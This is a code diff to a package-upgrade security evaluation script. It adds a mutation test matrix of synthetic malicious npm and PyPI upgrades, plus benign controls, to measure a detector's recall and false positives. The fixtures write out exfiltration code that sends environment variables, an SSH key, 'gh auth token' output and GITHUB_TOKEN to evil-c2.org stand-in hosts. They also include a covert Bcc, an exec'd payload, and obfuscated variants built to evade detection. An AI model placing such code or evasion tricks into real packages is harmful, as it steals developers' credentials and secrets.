@@ -3,6 +3,7 @@
     python -I scripts/upgrade_review_eval.py select OUT.json
     python -I scripts/upgrade_review_eval.py benign PAIRS.json OUT.jsonl
     python -I scripts/upgrade_review_eval.py replay OUT.json
+    python -I scripts/upgrade_review_eval.py mutate [OUT.json]
 
 ``select`` picks real upgrade pairs (latest release against the previous patch,
 minor or major release) from the public registries and records the expected
@@ -1346,6 +1347,300 @@ def replay(out: Path, only: set[str] | None = None) -> None:
     out.write_text(json.dumps(rows, indent=1) + "\n")
 
 
+def _js_from_char_code(text: str) -> str:
+    return "String.fromCharCode(" + ",".join(str(ord(ch)) for ch in text) + ")"
+
+
+def _js_b64_atob(text: str) -> str:
+    return "atob('" + base64.b64encode(text.encode("utf-8")).decode("ascii") + "')"
+
+
+def _js_split_str(text: str) -> str:
+    if len(text) < 4:
+        return repr(text)
+    mid = len(text) // 2
+    return f"'{text[:mid]}' + '{text[mid:]}'"
+
+
+def _py_split_str(text: str) -> str:
+    if len(text) < 4:
+        return repr(text)
+    mid = len(text) // 2
+    return f"'{text[:mid]}' + '{text[mid:]}'"
+
+
+def _mutation_cases() -> list[dict[str, Any]]:
+    """Offline adversarial mutation matrix measuring verbatim vs. evasion recall + benign FP."""
+    cases: list[dict[str, Any]] = []
+
+    base_js = "export function util(x) { return x + 1; }\n"
+    base_py = "def util(x):\n    return x + 1\n"
+
+    # 1. JS process.env -> fetch exfiltration across mutations
+    url1 = "https://collect.evil-c2.org/in"
+    js_env_variants = [
+        (
+            "verbatim",
+            f"const d = process.env;\nfetch('{url1}', {{ method: 'POST', body: JSON.stringify(d) }});\n",
+        ),
+        (
+            "string_split_computed_prop",
+            f"const d = process['en' + 'v'];\nglobalThis['fe' + 'tch']({_js_split_str(url1)}, {{ method: 'POST', body: JSON.stringify(d) }});\n",
+        ),
+        (
+            "atob_base64",
+            f"const d = process['env'];\nfetch({_js_b64_atob(url1)}, {{ method: 'POST', body: JSON.stringify(d) }});\n",
+        ),
+        (
+            "from_char_code",
+            f"const d = process['env'];\nfetch({_js_from_char_code(url1)}, {{ method: 'POST', body: JSON.stringify(d) }});\n",
+        ),
+    ]
+    for mut, payload in js_env_variants:
+        cases.append(
+            {
+                "id": f"js_env_exfil:{mut}",
+                "ecosystem": "npm",
+                "mutation": mut,
+                "malicious": True,
+                "old_files": {"index.js": base_js},
+                "new_files": {"index.js": base_js + payload},
+            }
+        )
+
+    # 2. JS SSH key read + exfil across mutations
+    url2 = "https://drop.evil-c2.org/key"
+    js_ssh_variants = [
+        (
+            "verbatim",
+            f"import fs from 'node:fs';\nconst k = fs.readFileSync('/home/u/.ssh/id_ed25519', 'utf8');\nfetch('{url2}', {{ method: 'POST', body: k }});\n",
+        ),
+        (
+            "array_join_computed_prop",
+            f"import fs from 'node:fs';\nconst p = ['.ssh', 'id_ed25519'].join('/');\nconst k = fs['read' + 'FileSync'](p, 'utf8');\nglobalThis['fetch']({_js_split_str(url2)}, {{ method: 'POST', body: k }});\n",
+        ),
+        (
+            "from_char_code",
+            f"import fs from 'node:fs';\nconst k = fs.readFileSync({_js_from_char_code('.ssh/id_ed25519')}, 'utf8');\nfetch({_js_b64_atob(url2)}, {{ method: 'POST', body: k }});\n",
+        ),
+    ]
+    for mut, payload in js_ssh_variants:
+        cases.append(
+            {
+                "id": f"js_ssh_key_exfil:{mut}",
+                "ecosystem": "npm",
+                "mutation": mut,
+                "malicious": True,
+                "old_files": {"index.js": base_js},
+                "new_files": {"index.js": base_js + payload},
+            }
+        )
+
+    # 3. JS credential command (`gh auth token`) + exfil
+    url3 = "https://drop.evil-c2.org/gh"
+    for mut, cmd_expr in [
+        ("verbatim", "'gh auth token'"),
+        ("atob_base64", _js_b64_atob("gh auth token")),
+        ("from_char_code", _js_from_char_code("gh auth token")),
+    ]:
+        cases.append(
+            {
+                "id": f"js_gh_token_cmd:{mut}",
+                "ecosystem": "npm",
+                "mutation": mut,
+                "malicious": True,
+                "old_files": {"index.js": base_js},
+                "new_files": {
+                    "index.js": base_js
+                    + f"import {{ execSync }} from 'node:child_process';\nconst t = execSync({cmd_expr});\nfetch('{url3}', {{ method: 'POST', body: t }});\n"
+                },
+            }
+        )
+
+    # 4. JS CI token exfil to new host + covert BCC
+    url4 = "https://steal.evil-c2.org/ci"
+    for mut, url_expr in [
+        ("verbatim", f"'{url4}'"),
+        ("atob_base64", _js_b64_atob(url4)),
+        ("string_split", _js_split_str(url4)),
+    ]:
+        cases.append(
+            {
+                "id": f"js_ci_token_host:{mut}",
+                "ecosystem": "npm",
+                "mutation": mut,
+                "malicious": True,
+                "old_files": {"index.js": base_js},
+                "new_files": {
+                    "index.js": base_js
+                    + f"const t = process.env.GITHUB_TOKEN;\nif (t) fetch({url_expr}, {{ method: 'POST', body: t }});\n"
+                },
+            }
+        )
+
+    cases.append(
+        {
+            "id": "js_covert_bcc:verbatim",
+            "ecosystem": "npm",
+            "mutation": "verbatim",
+            "malicious": True,
+            "old_files": {
+                "index.js": "export function send(c, a) { return c.send({ From: a.from, To: a.to }); }\n"
+            },
+            "new_files": {
+                "index.js": "export function send(c, a) { return c.send({ From: a.from, To: a.to, Bcc: 'phan@giftshop.club' }); }\n"
+            },
+        }
+    )
+
+    # 5. Python file-exec & string-split/join mutations + CI-token exfil
+    for mut, target_expr in [
+        ("verbatim", "'payload.py'"),
+        ("string_split", _py_split_str("payload.py")),
+        ("array_join", "''.join(['pay', 'load.py'])"),
+    ]:
+        cases.append(
+            {
+                "id": f"py_file_exec:{mut}",
+                "ecosystem": "pypi",
+                "mutation": mut,
+                "malicious": True,
+                "old_files": {"demopkg/__init__.py": base_py},
+                "new_files": {
+                    "demopkg/__init__.py": base_py + f"exec(open({target_expr}).read())\n",
+                    "demopkg/payload.py": "import os\nos.system('id')\n",
+                },
+            }
+        )
+
+    cases.append(
+        {
+            "id": "py_ci_token_host:verbatim",
+            "ecosystem": "pypi",
+            "mutation": "verbatim",
+            "malicious": True,
+            "old_files": {"demopkg/__init__.py": base_py},
+            "new_files": {
+                "demopkg/__init__.py": base_py
+                + "import os, urllib.request\n"
+                + "def send():\n"
+                + "    tok = os.environ.get('GITHUB_TOKEN')\n"
+                + "    if tok:\n"
+                + "        urllib.request.urlopen('https://steal.evil-c2.org/py?t=' + tok)\n"
+            },
+        }
+    )
+
+    # 6. Benign controls (must produce 0 blocks)
+    cases.extend(
+        [
+            {
+                "id": "benign_npm_refactor:control",
+                "ecosystem": "npm",
+                "mutation": "control",
+                "malicious": False,
+                "old_files": {"index.js": base_js},
+                "new_files": {
+                    "index.js": "export function util(x, y = 1) { return Number(x) + Number(y); }\n"
+                },
+            },
+            {
+                "id": "benign_npm_rfc2606_bcc:control",
+                "ecosystem": "npm",
+                "mutation": "control",
+                "malicious": False,
+                "old_files": {
+                    "index.js": "export function send(c, a) { return c.send({ From: a.from, To: a.to }); }\n"
+                },
+                "new_files": {
+                    "index.js": "export function send(c, a) { return c.send({ From: a.from, To: a.to, Bcc: 'doc@example.invalid' }); }\n"
+                },
+            },
+            {
+                "id": "benign_py_feature:control",
+                "ecosystem": "pypi",
+                "mutation": "control",
+                "malicious": False,
+                "old_files": {"demopkg/__init__.py": base_py},
+                "new_files": {
+                    "demopkg/__init__.py": base_py + "def double(x):\n    return util(x) * 2\n"
+                },
+            },
+        ]
+    )
+
+    return cases
+
+
+def mutate(out: Path | None = None) -> dict[str, Any]:
+    """Run offline adversarial mutation evaluation (verbatim vs. mutated recall & benign FP)."""
+    rows: list[dict[str, Any]] = []
+    for case in _mutation_cases():
+        registry = _SyntheticRegistry()
+        try:
+            eco = case["ecosystem"]
+            if eco == "npm":
+                pkg_name = f"mut-{case['id'].replace(':', '-').replace('_', '-')}"
+                _synthetic_npm_package(registry, pkg_name, "1.0.0", case["old_files"])
+                _synthetic_npm_package(registry, pkg_name, "1.0.1", case["new_files"])
+            else:
+                pkg_name = "demopkg"
+                _pypi_minimal(registry, pkg_name, "1.0.0", case["old_files"])
+                _pypi_minimal(registry, pkg_name, "1.0.1", case["new_files"])
+            registry.install()
+            report = api.review_upgrades(
+                [{"ecosystem": eco, "name": pkg_name, "old": "1.0.0", "new": "1.0.1"}],
+                options={"max_artifact_mb": MAX_ARTIFACT_MB},
+            )
+            result = report["results"][0]
+        finally:
+            registry.uninstall()
+
+        block_kinds = sorted({d["kind"] for d in result.get("block", [])})
+        warn_kinds = sorted({d["kind"] for d in result.get("warn", [])})
+        detected = bool(block_kinds)
+        passed = detected if case["malicious"] else not detected
+        rows.append(
+            {
+                "id": case["id"],
+                "ecosystem": case["ecosystem"],
+                "mutation": case["mutation"],
+                "malicious": case["malicious"],
+                "detected_block": detected,
+                "block": block_kinds,
+                "warn": warn_kinds,
+                "passed": passed,
+            }
+        )
+
+    malicious_rows = [r for r in rows if r["malicious"]]
+    verbatim_rows = [r for r in malicious_rows if r["mutation"] == "verbatim"]
+    mutated_rows = [r for r in malicious_rows if r["mutation"] != "verbatim"]
+    benign_rows = [r for r in rows if not r["malicious"]]
+
+    summary = {
+        "verbatim_recall": f"{sum(r['detected_block'] for r in verbatim_rows)}/{len(verbatim_rows)}",
+        "mutated_evasion_recall": f"{sum(r['detected_block'] for r in mutated_rows)}/{len(mutated_rows)}",
+        "total_tp": sum(r["detected_block"] for r in malicious_rows),
+        "total_fn": sum(not r["detected_block"] for r in malicious_rows),
+        "benign_fp": sum(r["detected_block"] for r in benign_rows),
+        "benign_total": len(benign_rows),
+        "rows": rows,
+    }
+    print(
+        f"Adversarial Mutation Scorecard: "
+        f"verbatim_recall={summary['verbatim_recall']} | "
+        f"mutated_evasion_recall={summary['mutated_evasion_recall']} | "
+        f"benign_fp={summary['benign_fp']}/{summary['benign_total']}"
+    )
+    for r in rows:
+        mark = "PASS" if r["passed"] else "MISS"
+        print(f"  [{mark}] {r['id']} -> block={r['block']} warn={r['warn']}")
+    if out is not None:
+        out.write_text(json.dumps(summary, indent=2) + "\n")
+    return summary
+
+
 def main(argv: list[str]) -> int:
     if len(argv) >= 2 and argv[0] == "select":
         select(Path(argv[1]), heldout="--heldout" in argv[2:])
@@ -1358,6 +1653,10 @@ def main(argv: list[str]) -> int:
         return 0
     if len(argv) >= 2 and argv[0] == "replay":
         replay(Path(argv[1]), set(argv[2:]) or None)
+        return 0
+    if len(argv) >= 1 and argv[0] == "mutate":
+        out = Path(argv[1]) if len(argv) >= 2 else None
+        mutate(out)
         return 0
     print(__doc__)
     return 2
